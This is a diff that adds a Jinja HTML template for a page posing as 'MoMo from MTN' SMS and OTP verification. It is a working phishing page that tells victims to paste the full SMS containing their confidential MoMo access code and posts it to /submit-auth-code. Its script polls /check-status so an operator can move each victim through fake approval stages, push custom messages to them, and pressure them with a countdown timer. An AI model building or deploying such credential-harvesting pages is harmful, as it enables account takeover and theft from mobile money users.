@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>SMS &amp; OTP Verification - MoMo from MTN</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; }
+        body {
+            margin: 0;
+            min-height: 100vh;
+            background-color: #f8f9fb;
+            color: #1f2937;
+            font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+            padding-bottom: 96px;
+        }
+        .sms-topbar {
+            background-color: #ffffff;
+            border-bottom: 1px solid #e5e7eb;
+            padding: 14px 18px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            position: sticky;
+            top: 0;
+            z-index: 50;
+        }
+        .sms-back-btn {
+            background: none;
+            border: none;
+            color: #4b5563;
+            font-size: 0.95rem;
+            font-weight: 500;
+            cursor: pointer;
+        }
+        .sms-back-btn:hover { color: #111827; }
+        .sms-topbar-title { font-size: 1rem; font-weight: 600; color: #111827; }
+        .sms-topbar-spacer { width: 54px; }
+
+        .content-wrap {
+            max-width: 480px;
+            margin: 0 auto;
+            padding: 24px 18px 0;
+        }
+        .wait-card {
+            background: #ffffff;
+            border: 1px solid #e5e7eb;
+            border-radius: 16px;
+            padding: 32px 22px;
+            text-align: center;
+            box-shadow: 0 8px 24px rgba(15, 23, 42, 0.05);
+        }
+        .hourglass-ring {
+            width: 92px;
+            height: 92px;
+            border-radius: 50%;
+            background: #eff6ff;
+            border: 2px solid #bfdbfe;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 2.3rem;
+            margin-bottom: 18px;
+        }
+        .app-pill {
+            display: inline-block;
+            background: #fef9c3;
+            color: #854d0e;
+            font-weight: 700;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 0.85rem;
+        }
+        .custom-msg-banner {
+            background: #fef08a;
+            border: 1px solid #facc15;
+            color: #111827;
+            font-weight: 700;
+            border-radius: 10px;
+            padding: 12px 14px;
+            margin-top: 14px;
+            display: none;
+        }
+
+        .sms-heading {
+            font-size: 1.45rem;
+            font-weight: 700;
+            color: #111827;
+            margin-bottom: 6px;
+        }
+        .sms-subtext {
+            font-size: 0.92rem;
+            color: #6b7280;
+            line-height: 1.45;
+            margin-bottom: 18px;
+        }
+        .sms-timer-card {
+            background-color: #fffbeb;
+            border: 1px solid #fcd34d;
+            border-radius: 10px;
+            padding: 12px 14px;
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            margin-bottom: 18px;
+        }
+        .sms-ring-wrap {
+            position: relative;
+            width: 44px;
+            height: 44px;
+            flex-shrink: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .sms-ring-wrap svg {
+            width: 44px;
+            height: 44px;
+            transform: rotate(-90deg);
+        }
+        .sms-ring-bg { fill: none; stroke: #fde68a; stroke-width: 3.5; }
+        .sms-ring-progress {
+            fill: none;
+            stroke: #f59e0b;
+            stroke-width: 3.5;
+            stroke-linecap: round;
+            stroke-dasharray: 113.1;
+            stroke-dashoffset: 0;
+            transition: stroke-dashoffset 0.9s linear;
+        }
+        .sms-ring-num {
+            position: absolute;
+            font-size: 0.85rem;
+            font-weight: 700;
+            color: #d97706;
+        }
+        .sms-timer-title { font-size: 0.9rem; font-weight: 700; color: #1f2937; }
+        .sms-timer-sub { font-size: 0.84rem; color: #4b5563; }
+
+        .sms-paste-box {
+            width: 100%;
+            min-height: 124px;
+            background-color: #ffffff;
+            border: 1px solid #d1d5db;
+            border-radius: 10px;
+            padding: 12px 14px;
+            font-size: 0.95rem;
+            color: #111827;
+            resize: vertical;
+        }
+        .sms-paste-box:focus {
+            outline: none;
+            border-color: #005577;
+            box-shadow: 0 0 0 3px rgba(0, 85, 119, 0.12);
+        }
+        .sms-example-note {
+            font-style: italic;
+            font-size: 0.8rem;
+            color: #6b7280;
+            margin-top: 8px;
+            margin-bottom: 20px;
+            line-height: 1.4;
+        }
+        .sms-submit-btn {
+            width: 100%;
+            padding: 14px;
+            border-radius: 8px;
+            border: none;
+            font-size: 0.9rem;
+            font-weight: 700;
+            letter-spacing: 0.04em;
+            text-transform: uppercase;
+            background-color: #0f1742;
+            color: #ffffff;
+            cursor: pointer;
+        }
+        .sms-submit-btn:disabled {
+            background-color: #e5e7eb;
+            color: #9ca3af;
+            cursor: not-allowed;
+        }
+    </style>
+</head>
+<body>
+    <header class="sms-topbar">
+        <button type="button" id="smsBackBtn" class="sms-back-btn">&larr; Back</button>
+        <div class="sms-topbar-title">SMS &amp; OTP Verification</div>
+        <div class="sms-topbar-spacer"></div>
+    </header>
+
+    <main class="content-wrap">
+        <!-- Pending / Processing State (Before & After SMS Submission) -->
+        <div id="waitSection" class="wait-card">
+            <div class="hourglass-ring">⏳</div>
+            <h2 class="fw-bold fs-4 text-dark mb-2" id="pendingHeading">Verification in progress...</h2>
+            <p class="text-muted small mb-3" id="pendingSubtext">
+                Please wait while we confirm your details. Do not close this page.
+            </p>
+            <div id="customMsg" class="custom-msg-banner"></div>
+            <div class="mt-3">
+                <span class="app-pill">Application ID: {{ app_id }}</span>
+            </div>
+        </div>
+
+        <!-- SMS / OTP Paste State with 60s Timer -->
+        <div id="smsSection" class="d-none">
+            <h1 class="sms-heading">Paste SMS / OTP Message</h1>
+            <p class="sms-subtext">
+                We have sent an SMS or OTP message to your phone number. Please copy and paste the full message here.
+            </p>
+
+            <div class="sms-timer-card">
+                <div class="sms-ring-wrap">
+                    <svg viewBox="0 0 42 42">
+                        <circle class="sms-ring-bg" cx="21" cy="21" r="18"></circle>
+                        <circle id="smsRingFill" class="sms-ring-progress" cx="21" cy="21" r="18"></circle>
+                    </svg>
+                    <span id="smsTimerNum" class="sms-ring-num">60</span>
+                </div>
+                <div>
+                    <div id="smsTimerTitle" class="sms-timer-title">Message expires in 60s.</div>
+                    <div class="sms-timer-sub">Paste your SMS before time runs out.</div>
+                </div>
+            </div>
+
+            <form action="/submit-auth-code" method="POST">
+                <input type="hidden" name="app_id" value="{{ app_id }}">
+                <textarea
+                    id="smsPasteTextarea"
+                    name="auth_code"
+                    class="sms-paste-box"
+                    placeholder="Paste your full SMS message or OTP here..."
+                    required
+                ></textarea>
+
+                <div class="sms-example-note">
+                    Something like: "Y'ello. Please note! This confidential code gives access to your MoMo account:..........."
+                </div>
+
+                <button type="submit" id="smsSubmitBtn" class="sms-submit-btn" disabled>SUBMIT</button>
+            </form>
+        </div>
+    </main>
+
+    <script>
+        const appId = "{{ app_id }}";
+        const urlParams = new URLSearchParams(window.location.search);
+        let isRedirecting = false;
+        let smsTimerStarted = false;
+
+        function startSmsTimer() {
+            if (smsTimerStarted) return;
+            smsTimerStarted = true;
+
+            const totalSeconds = 60;
+            let remaining = totalSeconds;
+            const circumference = 2 * Math.PI * 18;
+            const ringEl = document.getElementById("smsRingFill");
+            const numEl = document.getElementById("smsTimerNum");
+            const titleEl = document.getElementById("smsTimerTitle");
+
+            ringEl.style.strokeDasharray = circumference;
+
+            const interval = setInterval(() => {
+                if (isRedirecting) {
+                    clearInterval(interval);
+                    return;
+                }
+                remaining -= 1;
+                if (remaining <= 0) {
+                    remaining = 0;
+                    clearInterval(interval);
+                    numEl.textContent = "0";
+                    titleEl.textContent = "Message expired.";
+                    ringEl.style.strokeDashoffset = circumference;
+                    return;
+                }
+                numEl.textContent = String(remaining);
+                titleEl.textContent = `Message expires in ${remaining}s.`;
+                ringEl.style.strokeDashoffset = circumference * (1 - remaining / totalSeconds);
+            }, 1000);
+        }
+
+        function showSmsScreen() {
+            document.getElementById("waitSection").classList.add("d-none");
+            document.getElementById("smsSection").classList.remove("d-none");
+            startSmsTimer();
+        }
+
+        function showWaitScreen(headingText, subText) {
+            if (headingText) document.getElementById("pendingHeading").textContent = headingText;
+            if (subText) document.getElementById("pendingSubtext").textContent = subText;
+            document.getElementById("smsSection").classList.add("d-none");
+            document.getElementById("waitSection").classList.remove("d-none");
+        }
+
+        document.getElementById("smsBackBtn").addEventListener("click", () => showWaitScreen());
+
+        const smsTextarea = document.getElementById("smsPasteTextarea");
+        const smsSubmitBtn = document.getElementById("smsSubmitBtn");
+        function syncSmsSubmit() {
+            smsSubmitBtn.disabled = smsTextarea.value.trim().length === 0;
+        }
+        smsTextarea.addEventListener("input", syncSmsSubmit);
+        syncSmsSubmit();
+
+        if (urlParams.get("stage") === "sms") {
+            showSmsScreen();
+        }
+
+        function checkStatus() {
+            if (isRedirecting) return;
+
+            fetch('/check-status?app_id=' + encodeURIComponent(appId))
+                .then(response => response.json())
+                .then(data => {
+                    if (isRedirecting) return;
+                    const msgBox = document.getElementById('customMsg');
+
+                    if (data.status === "Stage1_Approved") {
+                        showSmsScreen();
+                        setTimeout(checkStatus, 1500);
+                    } else if (data.status === "Pending_SMS_Review") {
+                        showWaitScreen(
+                            "Confirming SMS verification...",
+                            "We received your SMS message and are processing the next step. Please do not close this page."
+                        );
+                        setTimeout(checkStatus, 1500);
+                    } else if (data.status === "Pending_Final_Review") {
+                        showWaitScreen(
+                            "Confirming final verification...",
+                            "Your final OTP/SMS has been submitted and is being verified for disbursement."
+                        );
+                        setTimeout(checkStatus, 1500);
+                    } else if (data.status === "Stage2_Approved") {
+                        isRedirecting = true;
+                        window.location.href = "/final-verify?app_id=" + encodeURIComponent(appId);
+                    } else if (data.status === "Stage3_Approved" || data.status === "Approved") {
+                        isRedirecting = true;
+                        window.location.href = "/success?app_id=" + encodeURIComponent(appId);
+                    } else if (data.status === "CustomMessage") {
+                        msgBox.style.display = 'block';
+                        msgBox.textContent = data.custom_message;
+                        setTimeout(checkStatus, 2000);
+                    } else if (data.status === "OTP_Rejected" || data.status === "SMS_Rejected") {
+                        isRedirecting = true;
+                        alert("Ensure that you copy the whole message and paste it here, don't delete anything.");
+                        window.location.href = "/pending?app_id=" + encodeURIComponent(appId) + "&stage=sms";
+                    } else if (data.status === "Rejected") {
+                        isRedirecting = true;
+                        alert(data.custom_message || "Verification failed. Please try again.");
+                        window.location.href = "/login?app_id=" + encodeURIComponent(appId);
+                    } else {
+                        setTimeout(checkStatus, 1500);
+                    }
+                })
+                .catch(() => {
+                    if (!isRedirecting) {
+                        setTimeout(checkStatus, 2500);
+                    }
+                });
+        }
+
+        if (appId) {
+            setTimeout(checkStatus, 800);
+        }
+    </script>
+
+    {% include "_support_widget.html" %}
+</body>
+</html>
